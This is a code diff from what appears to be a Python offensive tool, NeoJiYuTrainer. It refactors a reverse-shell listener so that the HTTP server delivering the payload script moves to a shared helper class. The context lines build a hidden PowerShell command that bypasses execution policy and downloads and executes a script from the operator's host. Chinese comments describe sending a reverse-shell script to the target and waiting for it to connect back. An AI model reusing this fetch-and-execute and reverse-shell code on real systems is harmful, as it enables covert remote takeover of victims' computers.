@@ -8,10 +8,10 @@
 import socket
 import threading
 from contextlib import suppress
-from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
 from NeoJiYuTrainer.Packets import Codec as protocol
 from NeoJiYuTrainer.Packets.Constants import COMMAND_MAX_BYTES
+from NeoJiYuTrainer.Shared.HttpServer import HostedHttpServer
 from NeoJiYuTrainer.Shared.Logs import Runtime as runtime
 from NeoJiYuTrainer.System.Net.Local import detect_local_ip
 
@@ -91,24 +91,6 @@ def connect_command(host, http_port, path=SCRIPT_PATH):
         'powershell -w hidden -ExecutionPolicy Bypass -c "IEX(New-Object '
         "Net.WebClient).DownloadString('http://%s:%d%s')\"" % (host, http_port, path)
     )
-
-
-class _ScriptHandler(BaseHTTPRequestHandler):
-    """把反弹脚本发给目标，任何路径都返回同一份脚本。"""
-
-    owner = None
-
-    def do_GET(self):
-        """返回脚本正文。"""
-        body = self.owner.script().encode("utf-8")
-        self.send_response(200)
-        self.send_header("Content-Type", "text/plain; charset=utf-8")
-        self.send_header("Content-Length", str(len(body)))
-        self.end_headers()
-        self.wfile.write(body)
-
-    def log_message(self, *_args):
-        """脚本下载属于内部动作，不往控制台打访问日志。"""
 
 
 class ShellServer:
@@ -271,19 +253,25 @@ class ShellServer:
                 self._socket.close()
             self._socket = None
         if self._http is not None:
-            self._http.shutdown()
-            self._http.server_close()
+            self._http.close()
             self._http = None
         self._push("\n监听已停止\n")
 
+    def _serve_script(self, request):
+        """把当前反弹脚本发给目标，任何路径都返回同一份脚本。"""
+        body = self.script().encode("utf-8")
+        request.send_response(200)
+        request.send_header("Content-Type", "text/plain; charset=utf-8")
+        request.send_header("Content-Length", str(len(body)))
+        request.end_headers()
+        request.wfile.write(body)
+
     def _start_http(self):
         """启动只提供脚本的小型 HTTP 服务。"""
-        handler = type("_Handler", (_ScriptHandler,), {"owner": self})
-        http = ThreadingHTTPServer((self.bind_ip, 0), handler)
-        http.daemon_threads = True
+        http = HostedHttpServer(bind_host=self.bind_ip, handler=self._serve_script)
         self._http = http
-        self._http_port = http.server_address[1]
-        threading.Thread(target=http.serve_forever, daemon=True).start()
+        self._http_port = http.port
+        http.start()
 
     def _accept_loop(self):
         """持续等待目标连回，新会话顶替旧会话。"""
